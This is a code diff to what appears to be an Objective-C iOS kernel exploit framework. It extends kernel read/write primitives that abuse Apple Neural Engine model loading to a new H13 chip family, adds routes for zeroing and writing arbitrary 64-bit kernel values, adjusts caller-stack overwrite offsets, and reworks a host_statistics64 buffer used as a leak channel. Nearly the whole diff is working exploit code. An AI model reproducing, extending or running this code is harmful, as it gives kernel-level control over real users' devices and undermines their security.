@@ -119,10 +119,17 @@ static const NSUInteger kMaxWriteValueLowOffsets[3] = {
     0x6aa8, 0x5cc8, 0x4ca0,
 };
 
-_Static_assert(sizeof(vm_statistics64_data_t) == 0x1a0,
-               "24B156 HOST_VM_INFO64 layout changed");
-_Static_assert(HOST_VM_INFO64_COUNT == 0x68,
-               "24B156 HOST_VM_INFO64 count changed");
+// Use the exact iOS 27 wire layout explicitly.  Older SDK headers expose a
+// shorter vm_statistics64_data_t, but the runtime still consumes and returns
+// the full 0x1a0-byte / 0x68-word HOST_VM_INFO64 record.
+enum {
+    KRWHostVMInfo64Size = 0x1a0,
+    KRWHostVMInfo64WordCount = KRWHostVMInfo64Size / sizeof(uint32_t),
+};
+_Static_assert(sizeof(vm_statistics64_data_t) <= KRWHostVMInfo64Size,
+               "SDK HOST_VM_INFO64 layout exceeds Terminus wire layout");
+_Static_assert(HOST_VM_INFO64_COUNT <= KRWHostVMInfo64WordCount,
+               "SDK HOST_VM_INFO64 count exceeds Terminus wire layout");
 _Static_assert(HOST_EXTMOD_INFO64_COUNT == 0x0c,
                "HOST_EXTMOD_INFO64 count changed");
 
@@ -415,20 +422,20 @@ static NSData *HostVMInfo64Copy(NSUInteger calls,
                                 kern_return_t *lastReturn,
                                 mach_msg_type_number_t *lastCount) {
     if (calls == 0) calls = 1;
-    vm_statistics64_data_t stats = {0};
+    uint32_t stats[KRWHostVMInfo64WordCount] = {0};
     kern_return_t kr = KERN_FAILURE;
     mach_msg_type_number_t count = 0;
     for (NSUInteger i = 0; i < calls; ++i) {
-        memset(&stats, 0, sizeof(stats));
-        count = HOST_VM_INFO64_COUNT;
+        memset(stats, 0, sizeof(stats));
+        count = KRWHostVMInfo64WordCount;
         kr = host_statistics64(mach_host_self(), HOST_VM_INFO64,
-                               (host_info64_t)&stats, &count);
-        if (kr != KERN_SUCCESS || count != HOST_VM_INFO64_COUNT) break;
+                               (host_info64_t)stats, &count);
+        if (kr != KERN_SUCCESS || count != KRWHostVMInfo64WordCount) break;
     }
     if (lastReturn) *lastReturn = kr;
     if (lastCount) *lastCount = count;
-    if (kr != KERN_SUCCESS || count != HOST_VM_INFO64_COUNT) return nil;
-    return [NSData dataWithBytes:&stats length:sizeof(stats)];
+    if (kr != KERN_SUCCESS || count != KRWHostVMInfo64WordCount) return nil;
+    return [NSData dataWithBytes:stats length:KRWHostVMInfo64Size];
 }
 
 // Allocation-free variant for the race hot path: the exploit's own ANE churn
@@ -440,7 +447,7 @@ static kern_return_t HostStatisticsFill(host_flavor_t flavor,
                                         NSUInteger calls,
                                         uint32_t *out,
                                         mach_msg_type_number_t *lastCount) {
-    if (expectedCount == 0 || expectedCount > HOST_VM_INFO64_COUNT) {
+    if (expectedCount == 0 || expectedCount > KRWHostVMInfo64WordCount) {
         return KERN_FAILURE;
     }
     if (calls == 0) calls = 1;
@@ -462,8 +469,10 @@ static NSData *HostStatisticsCacheCopy(host_flavor_t flavor,
                                        NSUInteger calls,
                                        kern_return_t *lastReturn,
                                        mach_msg_type_number_t *lastCount) {
-    if (expectedCount == 0 || expectedCount > HOST_VM_INFO64_COUNT) return nil;
-    uint32_t words[HOST_VM_INFO64_COUNT] = {0};
+    if (expectedCount == 0 || expectedCount > KRWHostVMInfo64WordCount) {
+        return nil;
+    }
+    uint32_t words[KRWHostVMInfo64WordCount] = {0};
     mach_msg_type_number_t count = 0;
     kern_return_t kr = HostStatisticsFill(flavor, expectedCount, calls, words,
                                           &count);
@@ -594,7 +603,38 @@ static const uint32_t kH12NativeReadSinkLowPlane = 235;
 
 static BOOL UsesH12NativeReadCarrier(const KRWTargetProfile *profile) {
     return profile && profile->readTemplate &&
-        strcmp(profile->readTemplate, "read_h12_template") == 0;
+        (strcmp(profile->readTemplate, "read_h12_template") == 0 ||
+         strcmp(profile->readTemplate, "read_h13_template") == 0);
+}
+
+static BOOL UsesH12NativeZeroCarrier(const KRWTargetProfile *profile) {
+    return profile && profile->zeroMapCount == 1 &&
+        profile->zeroTemplate &&
+        (strcmp(profile->zeroTemplate, "zero_h12_template") == 0 ||
+         strcmp(profile->zeroTemplate, "zero_h13_template") == 0);
+}
+
+// The A13/H12 builds need the exact-template direct-zero route because their
+// native zero carrier can republish parser residue.  H13's native zero
+// carrier is usable directly through the composed zero+max route.
+static BOOL UsesH12ExactZeroCarrier(const KRWTargetProfile *profile) {
+    return profile && profile->zeroMapCount == 1 &&
+        profile->readTemplate && profile->zeroTemplate &&
+        strcmp(profile->readTemplate, "read_h12_template") == 0 &&
+        strcmp(profile->zeroTemplate, "zero_h12_template") == 0;
+}
+
+// Static read templates carry their own native sink planes: read_h12_template
+// was built for the 27.2 x27 lane (235/236), read_h13_template for the 27.0
+// H13 x26 lane (237/238). The profile's sink lane is applied by the patch
+// step, so layout matching always uses the template-native low plane.
+static uint32_t NativeReadSinkLowPlaneForTemplate(
+    const KRWTargetProfile *profile) {
+    if (profile && profile->readTemplate &&
+        strcmp(profile->readTemplate, "read_h13_template") == 0) {
+        return 237;
+    }
+    return kH12NativeReadSinkLowPlane;
 }
 
 static BOOL H12NativeReadCarrierMatchesProfile(
@@ -607,14 +647,16 @@ static BOOL H12NativeReadCarrierMatchesProfile(
     // rewrites the two sink records, so the template itself is always matched
     // against its native planes and the profile only has to name a lane the
     // patch step knows.
-    if ((profile->readSinkLowPlane != kH12NativeReadSinkLowPlane &&
+    const uint32_t nativeSinkLowPlane =
+        NativeReadSinkLowPlaneForTemplate(profile);
+    if ((profile->readSinkLowPlane != nativeSinkLowPlane &&
          profile->readSinkLowPlane != 237) ||
         profile->readSinkHighPlane != profile->readSinkLowPlane + 1) {
         return NO;
     }
     const uint32_t expectedPlanes[KRWHWXNativeReadMapCount] = {
-        kH12NativeReadSinkLowPlane, 251,
-        kH12NativeReadSinkLowPlane + 1, 252,
+        nativeSinkLowPlane, 251,
+        nativeSinkLowPlane + 1, 252,
     };
     uint32_t groupSymbol = 0;
     for (NSUInteger index = 0;
@@ -1365,6 +1407,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     KRWCarrierFamily family = KRWCarrierFamilyAutomatic;
     NSString *carrier = ArgumentValue(arguments, @"--kpf-carrier=");
     if ([carrier isEqualToString:@"h12"]) family = KRWCarrierFamilyH12;
+    if ([carrier isEqualToString:@"h13"]) family = KRWCarrierFamilyH13;
     if ([carrier isEqualToString:@"h16"]) family = KRWCarrierFamilyH16;
     if ([carrier isEqualToString:@"h18"]) family = KRWCarrierFamilyH18;
     NSString *reason = nil;
@@ -1629,9 +1672,11 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     if (UsesH12NativeReadCarrier(_profile)) {
         // Locate the records by the planes the template was compiled with;
         // the profile's sink lane is applied when the carrier is patched.
+        const uint32_t nativeSinkLowPlane =
+            NativeReadSinkLowPlaneForTemplate(_profile);
         const uint32_t requiredPlanes[KRWHWXNativeReadMapCount] = {
-            kH12NativeReadSinkLowPlane, 251,
-            kH12NativeReadSinkLowPlane + 1, 252,
+            nativeSinkLowPlane, 251,
+            nativeSinkLowPlane + 1, 252,
         };
         if (!KRWHWXResolveNativeReadLayout(
                 _readTemplate, requiredPlanes, &_nativeReadLayout,
@@ -2245,12 +2290,12 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         dispatch_group_async(keepalive,
                              dispatch_get_global_queue(
                                  QOS_CLASS_USER_INITIATED, 0), ^{
-            vm_statistics64_data_t stats;
+            uint32_t stats[KRWHostVMInfo64WordCount];
             while (gKRWZeroRelayKeepalive) {
-                memset(&stats, 0, sizeof(stats));
-                mach_msg_type_number_t count = HOST_VM_INFO64_COUNT;
+                memset(stats, 0, sizeof(stats));
+                mach_msg_type_number_t count = KRWHostVMInfo64WordCount;
                 host_statistics64(mach_host_self(), HOST_VM_INFO64,
-                                  (host_info64_t)&stats, &count);
+                                  (host_info64_t)stats, &count);
                 usleep(40 * 1000);
             }
         });
@@ -2685,8 +2730,9 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         underlying.unsignedIntValue == 1 && stage.unsignedIntValue == 4;
     if (!expected) {
         return [self fail:[NSString stringWithFormat:
-            @"%@ did not reach the pinned post-store failure: loaded=%d handle=%llu error=%@",
-            op, result.loaded, result.programHandle,
+            @"%@ did not reach the pinned post-store failure: loaded=%d handle=%llu inputs=%u outputs=%u exception=%d error=%@",
+            op, result.loaded, result.programHandle, result.numInputs,
+            result.numOutputs, result.exceptionRaised,
             result.errorChain ?: @"missing-result"] code:22 error:error];
     }
     return YES;
@@ -2849,16 +2895,22 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     // the exact H12 carrier has eight inputs and one output.
     // This is a property of the carrier, not of the chip: every
     // AppleH11ANEInterface device loads it retargeted to its own subtype.
-    BOOL h12Completed = UsesH12NativeReadCarrier(_profile) &&
-        _profile->zeroMapCount == 1 && !result.exceptionRaised &&
+    BOOL h12Completed = UsesH12NativeZeroCarrier(_profile) &&
+        !result.exceptionRaised &&
         result.loaded && result.programHandle != 0 &&
         result.numInputs == 8 && result.numOutputs == 1 && !result.loadError;
-    if (!h12Completed &&
+    // H13's two-map zero-redirect carrier may complete successfully; the
+    // redirect suppresses the post-store helper writeback instead.
+    BOOL h13Completed = _profile->hwxCPUSubtype == 4 &&
+        _profile->zeroMapCount == 2 && !result.exceptionRaised &&
+        result.loaded && result.programHandle != 0 && !result.loadError;
+    const BOOL zeroCompleted = h12Completed || h13Completed;
+    if (!zeroCompleted &&
         ![self expectedFailResult:result op:@"zero64" error:error]) return NO;
     if (loadResult) *loadResult = result;
     [self emit:[NSString stringWithFormat:
         @"zero64 issued target=%@ transport=%@ elapsed_ms=%llu",
-        Hex64(address), h12Completed ? @"loaded" : @"post-store-reject",
+        Hex64(address), zeroCompleted ? @"loaded" : @"post-store-reject",
         ElapsedMilliseconds(operationStart)]];
     return YES;
 }
@@ -2946,14 +2998,20 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     BOOL h18Completed = _profile->zeroMapCount == 2 &&
         !result.exceptionRaised && result.loaded && result.programHandle != 0 &&
         result.numInputs == 7 && result.numOutputs == 1;
-    if (!h18Completed &&
+    // H13 (subtype 4) accepts the pinned max graph as a completed load
+    // instead of returning H12/H16's pinned post-store failure.
+    BOOL h13Completed = _profile->hwxCPUSubtype == 4 &&
+        !result.exceptionRaised && result.loaded && result.programHandle != 0 &&
+        result.numInputs == 7 && result.numOutputs == 1 && !result.loadError;
+    const BOOL maxCompleted = h18Completed || h13Completed;
+    if (!maxCompleted &&
         ![self expectedFailResult:result op:@"write64_max" error:error]) return NO;
     if (loadResult) *loadResult = result;
     if (!_suppressLogging) {
         [self emit:[NSString stringWithFormat:
             @"write64_max issued target=%@ value=%@ transport=%@ elapsed_ms=%llu",
             Hex64(address), Hex64(value),
-            h18Completed ? @"loaded" : @"post-store-reject",
+            maxCompleted ? @"loaded" : @"post-store-reject",
             ElapsedMilliseconds(operationStart)]];
     }
     return YES;
@@ -3333,7 +3391,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         return [self fail:@"write64_exact target window overflow"
                          code:29 error:error];
     }
-    const BOOL h12DirectZero = UsesH12NativeReadCarrier(_profile) && value == 0;
+    const BOOL h12DirectZero = UsesH12ExactZeroCarrier(_profile) && value == 0;
     if (UsesComposedExactWrite(_profile) && !h12DirectZero) {
         // Clear the target first so the unsigned-max carrier produces the
         // requested value exactly. UINT64_MAX needs no destructive clear.
@@ -3514,13 +3572,17 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         [NSProcessInfo.processInfo.arguments
             containsObject:@"--exact-literal-one-probe"];
     // H16 reloads the caller's procedure pointer from main-sp+0xe0, while
-    // H18 reloads it from main-sp+0xd8.  Each output plane advances four
-    // bytes, so the persistent caller-stack overwrite moves back two planes
-    // on H18.  The callee-saved x22/x19 lanes remain 97/98 and 103/104.
+    // H18 and the 27.0 H13 driver reload it from main-sp+0xd8.  Each output
+    // plane advances four bytes, so the persistent caller-stack overwrite
+    // moves back two planes on those builds.  The callee-saved x22/x19 lanes
+    // remain 97/98 and 103/104.
     const BOOL h18ExactLayout = _profile->zeroMapCount == 2;
     const uint32_t callerProcedureLowPlane =
-        _profile->callerProcedureLowPlane ?
-            _profile->callerProcedureLowPlane : (h18ExactLayout ? 163 : 165);
+        _profile->exactCallerProcedureLowPlane ?
+            _profile->exactCallerProcedureLowPlane :
+            (_profile->callerProcedureLowPlane ?
+                _profile->callerProcedureLowPlane :
+                (h18ExactLayout ? 163 : 165));
     const uint32_t callerProcedureHighPlane =
         callerProcedureLowPlane + 1;
     BOOL patched =
@@ -3557,7 +3619,13 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _profile->zeroMapCount == 2 && result &&
         !result.exceptionRaised && result.loaded && result.programHandle != 0 &&
         result.numInputs == 16 && result.numOutputs == 2 && !result.loadError;
-    if (!result || (!h18Completed &&
+    // H13 (subtype 4) accepts the pinned exact graph as a completed load
+    // without requiring the H18 --exact-loaded-probe opt-in.
+    BOOL h13Completed = _profile->hwxCPUSubtype == 4 && result &&
+        !result.exceptionRaised && result.loaded && result.programHandle != 0 &&
+        result.numInputs == 16 && result.numOutputs == 2 && !result.loadError;
+    const BOOL exactCompleted = h18Completed || h13Completed;
+    if (!result || (!exactCompleted &&
         ![self expectedFailResult:result op:@"write64_exact" error:error])) {
         _exactScratchReady = NO;
         if (!result && error && !*error) {
@@ -3569,7 +3637,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     [self emit:[NSString stringWithFormat:
         @"write64_exact PASS target=%@ value=%@ transport=%@ transient_target_zero=0 controls_ms=%llu carrier_ms=%llu total_ms=%llu",
         Hex64(address), Hex64(value),
-        h18Completed ? @"loaded" : @"post-store-reject", controlsMs, carrierMs,
+        exactCompleted ? @"loaded" : @"post-store-reject", controlsMs, carrierMs,
         ElapsedMilliseconds(exactStart)]];
     // Every direct exact invocation borrows the read graph's aux/envelope
     // links for its descriptor vector. Force the next read to republish the
@@ -4441,7 +4509,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         const uint64_t start = mach_absolute_time();
         NSUInteger polls = 0;
         BOOL visible = NO;
-        uint32_t words[HOST_VM_INFO64_COUNT];
+        uint32_t words[KRWHostVMInfo64WordCount];
         while (!visible) {
             mach_msg_type_number_t got = 0;
             ++polls;
@@ -4494,7 +4562,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _profile->bulkReadAckControlBase == 0 ||
         _profile->bulkReadAckDataBase == 0 ||
         _profile->bulkReadAckCount == 0 ||
-        _profile->bulkReadAckCount > HOST_VM_INFO64_COUNT ||
+        _profile->bulkReadAckCount > KRWHostVMInfo64WordCount ||
         [NSProcessInfo.processInfo.arguments
             containsObject:@"--no-store-calibration"]) return;
     _storeCalibrationAttempted = YES;
@@ -4577,8 +4645,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _profile->bulkReadAckDataBase == 0 ||
         _profile->bulkReadAckFlavor == 0 ||
         _profile->bulkReadAckCount == 0 ||
-        _profile->bulkReadCount > HOST_VM_INFO64_COUNT ||
-        _profile->bulkReadAckCount > HOST_VM_INFO64_COUNT ||
+        _profile->bulkReadCount > KRWHostVMInfo64WordCount ||
+        _profile->bulkReadAckCount > KRWHostVMInfo64WordCount ||
         windowSize != 16 || ackWindowSize < sizeof(uint64_t) ||
         ackWindowSize > kKernelPageSize ||
         __builtin_add_overflow(_profile->bulkReadControlBase,
@@ -4993,7 +5061,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             return NO;
         }
 
-        uint32_t words[HOST_VM_INFO64_COUNT] = {0};
+        uint32_t words[KRWHostVMInfo64WordCount] = {0};
         mach_msg_type_number_t hostCount = 0;
         kern_return_t hostReturn = HostStatisticsFill(
             _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
@@ -5047,7 +5115,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
             return [self fail:@"observed write poll limit reached"
                              code:87 error:error];
         }
-        uint32_t words[HOST_VM_INFO64_COUNT] = {0};
+        uint32_t words[KRWHostVMInfo64WordCount] = {0};
         mach_msg_type_number_t hostCount = 0;
         kern_return_t hostReturn = HostStatisticsFill(
             _profile->bulkReadFlavor, _profile->bulkReadCount, 1,
@@ -5135,8 +5203,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     KRWModelLoadResult *maxResult = nil;
     NSString *route = nil;
     BOOL issued = NO;
-    const BOOL h12DirectZero = UsesH12NativeReadCarrier(_profile) &&
-        _profile->zeroMapCount == 1 && value == 0;
+    const BOOL h12DirectZero = UsesH12ExactZeroCarrier(_profile) &&
+        value == 0;
     if (h12DirectZero) {
         // H12's native zero carrier can publish parser residue after the
         // zero store. Its sealed direct writer has a dedicated exact-zero
@@ -5178,8 +5246,8 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     KRWModelLoadResult *rollbackZero = nil;
     KRWModelLoadResult *rollbackMax = nil;
     BOOL rollbackIssued = NO;
-    const BOOL h12RollbackZero = UsesH12NativeReadCarrier(_profile) &&
-        _profile->zeroMapCount == 1 && baseline == 0;
+    const BOOL h12RollbackZero = UsesH12ExactZeroCarrier(_profile) &&
+        baseline == 0;
     if (h12RollbackZero) {
         rollbackIssued = [self write64AtAddress:address value:baseline
                                           error:&rollbackError];
@@ -6923,6 +6991,10 @@ static void KSLideLogToContext(void *opaque, const char *message) {
 - (BOOL)quiesceTransportWithTimeout:(NSTimeInterval)timeout
                               error:(NSError **)error {
     return [_transport drainPendingUnloadsWithTimeout:timeout error:error];
+}
+
+- (void)setHoldUnloads:(BOOL)enabled {
+    [_transport setHoldUnloads:enabled];
 }
 
 - (BOOL)teardownWithError:(NSError **)error {
